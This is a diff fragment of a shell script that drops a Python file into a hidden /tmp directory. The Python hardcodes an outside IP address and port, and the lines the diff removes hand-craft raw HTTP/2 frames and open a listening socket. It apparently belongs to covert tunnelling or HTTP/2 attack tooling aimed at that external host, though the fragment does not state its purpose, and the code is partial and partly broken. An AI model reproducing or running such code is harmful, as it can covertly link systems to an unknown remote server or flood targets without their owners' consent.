@@ -7,20 +7,6 @@ cat > $E/p.py <<'PYEOF'
 import subprocess,socket,struct,time,os,select
 H='84.32.231.121';P=2083;LP=18083;M=0x7fffffff
 A='84.32.231.121:2083'
-D='/tmp/.n2r-1109020';Q=D '/pause'
+D='/tmp/.n2r-1109020';Q=D+'/pause'
 PF='PRI * HTTP/2.0'+chr(13)+chr(10)+chr(13)+chr(10)+'SM'+chr(13)+chr(10)+chr(13)+chr(10)
-def f(t,l,s,p=''):
- return struct.pack('>I',len(p))[1:]+chr(t)+chr(l)+struct.pack('>I',s&0x7fffffff)+p
-def e(v,b,m=0):
- x=(1<<b)-1
- if v<x:return chr(m|v)
- o=[chr(m|x)];v-=x
- while v>=128:o.append(chr((v&127)|128));v>>=7
- o.append(chr(v));return ''.join(o)
-def q(s,pa='/'):
- return f(1,5,s,chr(130)+chr(135)+e(1,4)+e(len(A),7)+A+e(4,4)+e(len(pa),7)+pa)
-def st(v):return f(4,0,0,chr(0)+chr(4)+struct.pack('>I',v))
-def wu(s,v):return f(8,0,s,struct.pack('>I',v))
-def pg(p):return f(6,0,0,p)
-def rl():
- ls=socket.socket();ls.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)
+
